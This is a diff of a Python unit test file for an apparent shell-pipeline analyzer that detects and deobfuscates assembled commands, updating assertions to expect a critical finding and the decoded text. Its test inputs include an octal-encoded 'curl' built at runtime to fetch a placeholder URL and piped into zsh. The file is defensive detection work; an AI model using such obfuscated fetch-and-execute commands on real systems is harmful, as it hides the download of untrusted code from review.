@@ -33,12 +33,14 @@ class ShellPipeTests(unittest.TestCase):
     def test_encoded_inside_payload(self):
         a, text = self.pipe(r"""printf '%s' 't=$(printf "\143\165\162\154"); $t https://example.invalid/a' | /bin/zsh""")
         self.assertIn("download https://example.invalid/a", text)
-        self.assertEqual(len(a.findings), 1)
+        self.assertIn("[CRITICAL] found obfuscated/assembled command", text)
+        self.assertIn("deobfuscated: curl https://example.invalid/a", text)
 
     def test_percent_b_and_payload_changes(self):
         src = r"printf '%b' '\0145\0143\0150\0157 hi' | sh"
-        a, _ = self.pipe(src)
+        a, text = self.pipe(src)
         self.assertEqual(a.payload, "echo hi")
+        self.assertIn("deobfuscated: echo hi", text)
         self.assertNotEqual(steps(analyze(src, host())), steps(analyze(src.replace("hi", "bye"), host())))
 
     def test_oversize_field_is_unknown(self):
